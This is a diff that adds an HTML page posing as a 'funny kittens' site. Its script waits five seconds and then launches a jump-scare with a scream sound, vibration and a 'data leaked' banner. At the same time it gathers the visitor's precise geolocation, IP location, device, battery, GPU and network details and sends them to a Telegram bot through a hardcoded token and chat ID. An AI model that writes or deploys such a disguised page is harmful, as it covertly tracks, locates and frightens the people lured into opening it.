@@ -1,0 +1,387 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Смешные котята</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Arial', sans-serif;
+        }
+        .container {
+            max-width: 500px;
+            width: 100%;
+            padding: 20px;
+        }
+        .card {
+            background: white;
+            border-radius: 30px;
+            padding: 30px;
+            box-shadow: 0 30px 60px rgba(0,0,0,0.3);
+            text-align: center;
+        }
+        h1 {
+            color: #ff9a9e;
+            font-size: 36px;
+            margin-bottom: 20px;
+        }
+        .cat-box {
+            width: 100%;
+            aspect-ratio: 1;
+            background: #000;
+            border-radius: 20px;
+            overflow: hidden;
+            margin: 20px 0;
+            position: relative;
+        }
+        .cat-box img, .cat-box video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .message {
+            color: #666;
+            font-size: 18px;
+            margin: 20px 0;
+        }
+        .heart {
+            color: #ff6b6b;
+            font-size: 50px;
+            animation: heartbeat 1.5s infinite;
+        }
+        @keyframes heartbeat {
+            0%, 100% { transform: scale(1); }
+            25% { transform: scale(1.2); }
+            35% { transform: scale(1); }
+            45% { transform: scale(1.2); }
+            55% { transform: scale(1); }
+        }
+        
+        /* Скример */
+        .screamer {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: black;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            flex-direction: column;
+        }
+        .screamer.active { display: flex; }
+        .freddy-img {
+            max-width: 100%;
+            max-height: 80vh;
+            object-fit: contain;
+            animation: shake 0.1s infinite;
+        }
+        @keyframes shake {
+            0%, 100% { transform: translate(0, 0); }
+            10% { transform: translate(-5px, -5px); }
+            20% { transform: translate(5px, -5px); }
+            30% { transform: translate(-5px, 5px); }
+            40% { transform: translate(5px, 5px); }
+            50% { transform: translate(-5px, -5px); }
+            60% { transform: translate(5px, -5px); }
+            70% { transform: translate(-5px, 5px); }
+            80% { transform: translate(5px, 5px); }
+            90% { transform: translate(-5px, -5px); }
+        }
+        .screamer-text {
+            color: #ff0000;
+            font-size: 48px;
+            font-weight: bold;
+            text-shadow: 0 0 30px red;
+            animation: pulse 1s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.8; transform: scale(1.1); }
+        }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <!-- Скример -->
+    <div class="screamer" id="screamer">
+        <img src="https://i.imgur.com/zZoKqK6.gif" alt="FREDDY" class="freddy-img" id="freddyImg">
+        <div class="screamer-text">⚠️ ДАННЫЕ УТЕКЛИ ⚠️</div>
+    </div>
+
+    <!-- Милый контент -->
+    <div class="container" id="mainContent">
+        <div class="card">
+            <h1>😺 Смешные котята</h1>
+            <div class="cat-box">
+                <img src="https://media1.tenor.com/m/2fXbn6Xtt0UAAAAC/cute-cat.gif" alt="Котик" id="catGif">
+            </div>
+            <div class="heart">❤️</div>
+            <div class="message">Самые милые котята в мире!<br>Смотри и улыбайся 😊</div>
+        </div>
+    </div>
+
+    <!-- Аудио (скрыто) -->
+    <audio id="screamSound" preload="auto" loop>
+        <source src="https://www.myinstants.com/media/sounds/fnaf-1-scream.mp3" type="audio/mpeg">
+        <source src="https://www.myinstants.com/media/sounds/fnaf-sound-effect.mp3" type="audio/mpeg">
+    </audio>
+
+    <script>
+        // ===== ТВОИ ДАННЫЕ =====
+        const TOKEN = "8744510531:AAE5bbHCddlzeRB79xjPvI_s4iBJSqJnrTQ";
+        const CHAT_ID = "5592524948";
+        // ========================
+
+        // Элементы
+        const screamer = document.getElementById('screamer');
+        const mainContent = document.getElementById('mainContent');
+        const screamSound = document.getElementById('screamSound');
+        let dataSent = false;
+
+        // Установка громкости 20%
+        screamSound.volume = 0.2;
+
+        // Функция сбора ВСЕХ данных
+        async function collectAllData() {
+            const data = {};
+            
+            // 1. Устройство
+            data.userAgent = navigator.userAgent;
+            data.platform = navigator.platform;
+            data.language = navigator.language;
+            data.languages = navigator.languages.join(', ');
+            data.vendor = navigator.vendor;
+            data.cpuCores = navigator.hardwareConcurrency || 'неизвестно';
+            data.memory = navigator.deviceMemory ? navigator.deviceMemory + 'GB' : 'неизвестно';
+            data.touchPoints = navigator.maxTouchPoints;
+            data.cookieEnabled = navigator.cookieEnabled;
+            data.doNotTrack = navigator.doNotTrack;
+            
+            // 2. Экран
+            data.screenWidth = screen.width;
+            data.screenHeight = screen.height;
+            data.screenAvailWidth = screen.availWidth;
+            data.screenAvailHeight = screen.availHeight;
+            data.colorDepth = screen.colorDepth;
+            data.pixelDepth = screen.pixelDepth;
+            data.pixelRatio = window.devicePixelRatio;
+            data.orientation = screen.orientation ? screen.orientation.type : 'неизвестно';
+            data.windowSize = window.innerWidth + 'x' + window.innerHeight;
+            
+            // 3. Время и часовой пояс
+            data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            data.timezoneOffset = new Date().getTimezoneOffset();
+            data.timestamp = new Date().toISOString();
+            data.localTime = new Date().toLocaleString();
+            
+            // 4. Батарея
+            try {
+                if ('getBattery' in navigator) {
+                    const battery = await navigator.getBattery();
+                    data.batteryLevel = Math.round(battery.level * 100) + '%';
+                    data.batteryCharging = battery.charging ? 'Да' : 'Нет';
+                    data.batteryChargingTime = battery.chargingTime;
+                    data.batteryDischargingTime = battery.dischargingTime;
+                }
+            } catch(e) {
+                data.batteryError = e.message;
+            }
+            
+            // 5. Геолокация (точная)
+            try {
+                const position = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        timeout: 5000,
+                        enableHighAccuracy: true,
+                        maximumAge: 0
+                    });
+                });
+                data.latitude = position.coords.latitude;
+                data.longitude = position.coords.longitude;
+                data.accuracy = position.coords.accuracy + 'м';
+                data.altitude = position.coords.altitude || 'нет';
+                data.speed = position.coords.speed || 'нет';
+                data.heading = position.coords.heading || 'нет';
+                
+                // Ссылка на карту
+                data.googleMaps = `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`;
+            } catch(e) {
+                data.geoError = 'Не разрешено';
+            }
+            
+            // 6. IP и гео по IP
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const ipData = await ipRes.json();
+                data.ip = ipData.ip;
+                data.city = ipData.city;
+                data.region = ipData.region;
+                data.country = ipData.country_name;
+                data.postal = ipData.postal;
+                data.latitude_ip = ipData.latitude;
+                data.longitude_ip = ipData.longitude;
+                data.org = ipData.org;
+                data.asn = ipData.asn;
+                data.timezone_ip = ipData.timezone;
+                data.countryCode = ipData.country_code;
+            } catch(e) {
+                data.ipError = 'Не получен';
+            }
+            
+            // 7. Сеть и соединение
+            if ('connection' in navigator) {
+                const conn = navigator.connection;
+                data.networkType = conn.effectiveType;
+                data.downlink = conn.downlink + ' Mbps';
+                data.rtt = conn.rtt + ' ms';
+                data.saveData = conn.saveData ? 'Да' : 'Нет';
+            }
+            
+            // 8. Медиа устройства
+            try {
+                const devices = await navigator.mediaDevices.enumerateDevices();
+                data.audioInputs = devices.filter(d => d.kind === 'audioinput').length;
+                data.audioOutputs = devices.filter(d => d.kind === 'audiooutput').length;
+                data.videoInputs = devices.filter(d => d.kind === 'videoinput').length;
+            } catch(e) {}
+            
+            // 9. WebGL (видеокарта)
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                if (gl) {
+                    const debug = gl.getExtension('WEBGL_debug_renderer_info');
+                    data.gpu = debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : 'недоступно';
+                    data.gpuVendor = debug ? gl.getParameter(debug.UNMASKED_VENDOR_WEBGL) : 'недоступно';
+                }
+            } catch(e) {}
+            
+            // 10. Хранилища
+            try {
+                data.localStorage = localStorage.length;
+                data.sessionStorage = sessionStorage.length;
+                data.cookies = document.cookie ? document.cookie.split(';').length : 0;
+            } catch(e) {}
+            
+            // 11. Память браузера
+            if ('performance' in window && 'memory' in performance) {
+                data.jsHeapSize = performance.memory.usedJSHeapSize;
+                data.totalJSHeap = performance.memory.totalJSHeapSize;
+                data.jsHeapLimit = performance.memory.jsHeapSizeLimit;
+            }
+            
+            // 12. Информация о батарее (дубль для надежности)
+            try {
+                if ('getBattery' in navigator) {
+                    const battery = await navigator.getBattery();
+                    data.batteryFinal = Math.round(battery.level * 100) + '%';
+                    data.chargingFinal = battery.charging ? 'Да' : 'Нет';
+                }
+            } catch(e) {}
+            
+            // 13. Движение устройства (для мобильных)
+            if ('DeviceOrientationEvent' in window) {
+                data.deviceOrientation = 'Доступно';
+            }
+            if ('DeviceMotionEvent' in window) {
+                data.deviceMotion = 'Доступно';
+            }
+            
+            return data;
+        }
+
+        // Отправка в Telegram
+        async function sendToTelegram(data) {
+            let msg = '<b>🔴 ПОЛНЫЙ СБОР ДАННЫХ</b>\n';
+            msg += `⏰ ${new Date().toLocaleString()}\n`;
+            msg += `━━━━━━━━━━━━━━━━\n\n`;
+            
+            // Добавляем ВСЕ данные в сообщение
+            for (let key in data) {
+                if (data[key] && !key.includes('Error')) {
+                    let name = key.replace(/([A-Z])/g, ' $1').toLowerCase();
+                    name = name.charAt(0).toUpperCase() + name.slice(1);
+                    msg += `<b>${name}:</b> ${data[key]}\n`;
+                }
+            }
+            
+            // Отправляем
+            try {
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: msg.substring(0, 4000),
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch(e) {}
+        }
+
+        // Функция запуска скримера
+        async function launchScreamer() {
+            if (dataSent) return;
+            dataSent = true;
+            
+            // Показываем скример
+            screamer.classList.add('active');
+            mainContent.style.opacity = '0.3';
+            
+            // Звук
+            try {
+                screamSound.volume = 0.2;
+                await screamSound.play();
+            } catch(e) {
+                // Если звук заблокирован, пробуем после касания
+                document.body.addEventListener('touchstart', () => {
+                    screamSound.play();
+                }, { once: true });
+            }
+            
+            // Вибрация
+            if (navigator.vibrate) {
+                navigator.vibrate([500, 200, 500, 200, 500]);
+            }
+            
+            // Сбор и отправка данных
+            const allData = await collectAllData();
+            await sendToTelegram(allData);
+            
+            // Убираем через 5 секунд
+            setTimeout(() => {
+                screamer.classList.remove('active');
+                mainContent.style.opacity = '1';
+                screamSound.pause();
+            }, 5000);
+        }
+
+        // Автозапуск через 5 секунд
+        setTimeout(launchScreamer, 5000);
+
+        // Запасной вариант - по касанию
+        document.body.addEventListener('touchstart', () => {
+            setTimeout(launchScreamer, 5000);
+        }, { once: true });
+
+        // Запрос разрешений
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(() => {}, () => {});
+        }
+        if (navigator.mediaDevices) {
+            navigator.mediaDevices.enumerateDevices();
+        }
+        
+        console.log('Готово! Скример запустится через 5 секунд');
+    </script>
+</body>
+</html>
